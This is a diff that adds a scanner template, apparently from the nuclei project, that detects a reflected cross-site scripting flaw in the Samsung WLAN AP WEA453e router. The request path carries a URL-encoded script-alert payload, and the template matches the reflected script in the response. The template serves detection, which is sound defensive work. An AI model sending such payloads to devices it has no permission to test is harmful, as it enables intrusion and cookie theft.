@@ -1,0 +1,35 @@
+id: samsung-wlan-ap-xss
+name: Samsung WLAN AP WEA453e - Cross-Site Scripting
+author: pikpikcu
+severity: high
+description: Samsung WLAN AP WEA453e router contains a cross-site scripting vulnerability. An attacker can execute arbitrary script and thus steal cookie-based authentication credentials and launch other attacks.
+tags:
+- xss
+- samsung
+- vuln
+- nuclei
+references:
+- https://iryl.info/2020/11/27/exploiting-samsung-router-wlan-ap-wea453e/
+info:
+  cwe-id: CWE-80
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /%3Cscript%3Ealert(document.domain)%3C/script%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - /tmp/www/<script>alert(document.domain)</script>
+  - type: status
+    status:
+    - 404
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
